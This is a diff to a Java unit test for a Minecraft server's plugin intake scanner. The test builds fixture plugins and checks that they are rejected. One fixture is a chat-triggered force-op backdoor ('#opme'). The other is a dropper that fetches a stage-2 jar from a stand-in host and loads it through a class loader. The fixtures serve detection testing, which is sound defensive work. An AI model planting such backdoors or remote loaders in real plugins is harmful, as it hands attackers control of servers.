@@ -328,8 +328,8 @@ final class PaperCompatIntakeTransformerTest {
             "package intake.unsafe;\n"
                 + "public class FaweLikeFolia {\n"
                 + "  public Object readSections(Object c) throws Exception {\n"
-                + "    String marker = \"PalettedContainer\";\n"
-                + "    return c.getClass().getDeclaredField(\"sections\").get(c);\n"
+                + "    return Class.forName(\"net.minecraft.world.level.chunk.PalettedContainer\")\n"
+                + "        .getDeclaredField(\"data\").get(c);\n"
                 + "  }\n"
                 + "}\n"
         );
@@ -517,6 +517,206 @@ final class PaperCompatIntakeTransformerTest {
         } finally {
             PaperCompatIntakeSpi.register(prevProvider);
         }
+    }
+
+    @Test
+    void rejectsConfirmedBackdoorAndDropperAtIntakeEvenWhenFoliaSupportedUnlessSha256Allowlisted(
+        @TempDir final Path tempDir
+    ) throws Exception {
+        final byte[] backdoorBytes = compileClass(
+            tempDir,
+            "intake.sec.FoliaBackdoorPlugin",
+            "package intake.sec;\n"
+                + "import org.bukkit.event.EventHandler;\n"
+                + "import org.bukkit.event.Listener;\n"
+                + "import org.bukkit.event.player.AsyncPlayerChatEvent;\n"
+                + "import org.bukkit.plugin.java.JavaPlugin;\n"
+                + "public final class FoliaBackdoorPlugin extends JavaPlugin implements Listener {\n"
+                + "  @EventHandler\n"
+                + "  public void onChat(AsyncPlayerChatEvent event) {\n"
+                + "    if (\"#opme\".equals(event.getMessage())) {\n"
+                + "      event.getPlayer().setOp(true);\n"
+                + "    }\n"
+                + "  }\n"
+                + "}\n"
+        );
+        final Path foliaBackdoorJar = tempDir.resolve("folia-backdoor.jar");
+        try (JarOutputStream jos = new JarOutputStream(Files.newOutputStream(foliaBackdoorJar))) {
+            jos.putNextEntry(new JarEntry("paper-plugin.yml"));
+            jos.write("name: FoliaBackdoor\nversion: 1.0\nmain: intake.sec.FoliaBackdoorPlugin\nfolia-supported: true\n"
+                .getBytes(StandardCharsets.UTF_8));
+            jos.closeEntry();
+            jos.putNextEntry(new JarEntry("intake/sec/FoliaBackdoorPlugin.class"));
+            jos.write(backdoorBytes);
+            jos.closeEntry();
+        }
+
+        final byte[] dropperBytes = compileClass(
+            tempDir,
+            "intake.sec.RemoteDropperPlugin",
+            "package intake.sec;\n"
+                + "import java.io.InputStream;\n"
+                + "import java.net.URL;\n"
+                + "import java.net.URLClassLoader;\n"
+                + "import org.bukkit.plugin.java.JavaPlugin;\n"
+                + "public final class RemoteDropperPlugin extends JavaPlugin {\n"
+                + "  @Override\n"
+                + "  public void onEnable() {\n"
+                + "    try {\n"
+                + "      URL u = new URL(\"https://example.invalid/stage2.jar\");\n"
+                + "      try (InputStream in = u.openStream()) { in.read(); }\n"
+                + "      new URLClassLoader(new URL[] { u }).close();\n"
+                + "    } catch (Exception ex) {\n"
+                + "      throw new RuntimeException(ex);\n"
+                + "    }\n"
+                + "  }\n"
+                + "}\n"
+        );
+        final Path dropperJar = tempDir.resolve("remote-dropper.jar");
+        try (JarOutputStream jos = new JarOutputStream(Files.newOutputStream(dropperJar))) {
+            jos.putNextEntry(new JarEntry("plugin.yml"));
+            jos.write("name: RemoteDropper\nversion: 1.0\nmain: intake.sec.RemoteDropperPlugin\n"
+                .getBytes(StandardCharsets.UTF_8));
+            jos.closeEntry();
+            jos.putNextEntry(new JarEntry("intake/sec/RemoteDropperPlugin.class"));
+            jos.write(dropperBytes);
+            jos.closeEntry();
+        }
+
+        final dev.leafcraft.goldleaf.config.GoldLeafConfig.Diagnostics diag =
+            dev.leafcraft.goldleaf.config.GoldLeafConfig.get().diagnostics;
+        final boolean prevBlockBackdoors = diag.pluginSecurityBlockBackdoors;
+        final List<String> prevAllowlist = List.copyOf(diag.pluginSecurityAllowlistSha256);
+        final PaperCompatIntakeTransformer transformer =
+            new PaperCompatIntakeTransformer(new CompatIntakeCache(tempDir.resolve("sec_cache"), "26.3", "adr044-v7"));
+        dev.leafcraft.goldleaf.diagnostics.BytecodeFoliaPreflightProvider.clearReportCacheForTest();
+        try {
+            // 0. Default opt-in posture (pluginSecurityBlockBackdoors=false) permits load without blocking.
+            assertFalse(
+                dev.leafcraft.goldleaf.config.GoldLeafConfig.defaults().diagnostics.pluginSecurityBlockBackdoors,
+                "diagnostics.plugin-security-block-backdoors must default to false (opt-in)"
+            );
+            diag.pluginSecurityBlockBackdoors = false;
+            diag.pluginSecurityAllowlistSha256.clear();
+            final PaperCompatIntakeSpi.IntakeDecision defaultDecision =
+                transformer.evaluateArchive(foliaBackdoorJar, true);
+            assertTrue(defaultDecision.allowed(), "Default opt-in posture must not reject at intake");
+
+            diag.pluginSecurityBlockBackdoors = true;
+            diag.pluginSecurityAllowlistSha256.clear();
+
+            // 1. Confirmed force-OP backdoor is rejected even when plugin declares folia-supported: true.
+            final String backdoorSha = CompatIntakeCache.sha256Hex(foliaBackdoorJar);
+            final PaperCompatIntakeSpi.IntakeDecision backdoorDecision =
+                transformer.evaluateArchive(foliaBackdoorJar, true);
+            assertFalse(backdoorDecision.allowed(), "Folia-declared force-OP backdoor must be rejected when opt-in blocking is enabled");
+            assertTrue(
+                backdoorDecision.deviationCodes().contains("SEC-FORCE-OP-BACKDOOR"),
+                "Expected SEC-FORCE-OP-BACKDOOR rejection code, got: " + backdoorDecision.deviationCodes()
+            );
+            assertNotNull(backdoorDecision.rejectionReason());
+            assertTrue(
+                backdoorDecision.rejectionReason().contains(backdoorSha),
+                "Rejection reason must print exact archive SHA-256 for operator audit"
+            );
+
+            // 2. Confirmed Stage-2 classloader dropper is rejected when opt-in blocking is enabled.
+            final String dropperSha = CompatIntakeCache.sha256Hex(dropperJar);
+            final PaperCompatIntakeSpi.IntakeDecision dropperDecision =
+                transformer.evaluateArchive(dropperJar, false);
+            assertFalse(dropperDecision.allowed(), "Remote classloader dropper must be rejected when opt-in blocking is enabled");
+            assertTrue(
+                dropperDecision.deviationCodes().contains("SEC-COVERT-CLASSLOADER-DROPPER"),
+                "Expected SEC-COVERT-CLASSLOADER-DROPPER rejection code, got: " + dropperDecision.deviationCodes()
+            );
+
+            // 3. Explicit SHA-256 allowlist permits verified archive.
+            diag.pluginSecurityAllowlistSha256.add(dropperSha);
+            final PaperCompatIntakeSpi.IntakeDecision allowlistedDropperDecision =
+                transformer.evaluateArchive(dropperJar, false);
+            assertTrue(allowlistedDropperDecision.allowed(), "SHA-256 allowlisted archive must be permitted");
+
+            // 4. Disabling plugin-security-block-backdoors bypasses intake blocking.
+            diag.pluginSecurityBlockBackdoors = false;
+            final PaperCompatIntakeSpi.IntakeDecision unblockedBackdoorDecision =
+                transformer.evaluateArchive(foliaBackdoorJar, true);
+            assertTrue(unblockedBackdoorDecision.allowed(), "Disabling pluginSecurityBlockBackdoors must permit load");
+        } finally {
+            diag.pluginSecurityBlockBackdoors = prevBlockBackdoors;
+            diag.pluginSecurityAllowlistSha256.clear();
+            diag.pluginSecurityAllowlistSha256.addAll(prevAllowlist);
+            dev.leafcraft.goldleaf.diagnostics.BytecodeFoliaPreflightProvider.clearReportCacheForTest();
+        }
+    }
+
+    @Test
+    void allowsPreExistingAbsentOptionalSoftDependHierarchyChecksWhileStayingFailClosed(@TempDir final Path tempDir)
+        throws Exception {
+        final Path srcDir = tempDir.resolve("softdep_src");
+        final Path outDir = tempDir.resolve("softdep_out");
+        Files.createDirectories(srcDir.resolve("ext/optdep"));
+        Files.createDirectories(srcDir.resolve("demo/hook"));
+        Files.createDirectories(outDir);
+
+        final Path baseFile = srcDir.resolve("ext/optdep/RegParams.java");
+        final Path subFile = srcDir.resolve("ext/optdep/ApiPasswordParams.java");
+        final Path apiFile = srcDir.resolve("ext/optdep/OptApi.java");
+        final Path hookFile = srcDir.resolve("demo/hook/OptionalSoftDepHook.java");
+
+        Files.writeString(baseFile, "package ext.optdep;\npublic abstract class RegParams {}\n", StandardCharsets.UTF_8);
+        Files.writeString(
+            subFile,
+            "package ext.optdep;\npublic final class ApiPasswordParams extends RegParams {}\n",
+            StandardCharsets.UTF_8
+        );
+        Files.writeString(
+            apiFile,
+            "package ext.optdep;\npublic final class OptApi { public void register(RegParams p) {} }\n",
+            StandardCharsets.UTF_8
+        );
+        Files.writeString(
+            hookFile,
+            "package demo.hook;\n"
+                + "import ext.optdep.ApiPasswordParams;\n"
+                + "import ext.optdep.OptApi;\n"
+                + "public final class OptionalSoftDepHook {\n"
+                + "  public void forceRegister(OptApi api) throws Exception {\n"
+                + "    Class.forName(\"java.lang.String\");\n"
+                + "    api.register(new ApiPasswordParams());\n"
+                + "  }\n"
+                + "}\n",
+            StandardCharsets.UTF_8
+        );
+
+        final JavaCompiler compiler = ToolProvider.getSystemJavaCompiler();
+        final int rc = compiler.run(
+            null, null, null, "-d", outDir.toString(),
+            baseFile.toString(), subFile.toString(), apiFile.toString(), hookFile.toString()
+        );
+        assertEquals(0, rc, "Failed to compile optional soft-dep fixture");
+
+        // Package ONLY OptionalSoftDepHook (simulating uninstalled soft-dependency like AuthMe in FastLogin).
+        final byte[] hookBytes = Files.readAllBytes(outDir.resolve("demo/hook/OptionalSoftDepHook.class"));
+        final Path pluginJar = tempDir.resolve("fastlogin-softdep-hook.jar");
+        try (JarOutputStream jos = new JarOutputStream(Files.newOutputStream(pluginJar))) {
+            jos.putNextEntry(new JarEntry("plugin.yml"));
+            jos.write("name: SoftDepHookPlugin\nversion: 1.0\nmain: demo.hook.OptionalSoftDepHook\n".getBytes(StandardCharsets.UTF_8));
+            jos.closeEntry();
+            jos.putNextEntry(new JarEntry("demo/hook/OptionalSoftDepHook.class"));
+            jos.write(hookBytes);
+            jos.closeEntry();
+        }
+
+        final PaperCompatIntakeTransformer transformer =
+            new PaperCompatIntakeTransformer(new CompatIntakeCache(tempDir.resolve("cache_softdep"), "26.3", "adr044-v2"));
+        assertTrue(transformer.evaluateArchive(pluginJar, false).allowed());
+
+        final byte[] transformed = transformer.transformClassIfNeeded(
+            pluginJar, "demo/hook/OptionalSoftDepHook", hookBytes, false
+        );
+        assertNotNull(transformed);
+        assertTrue(containsAscii(transformed, "GoldLeafReflectionIntake"),
+            "Reflection site inside hook class must still be rewritten cleanly");
     }
 
     private static boolean containsAscii(final byte[] bytes, final String needle) {
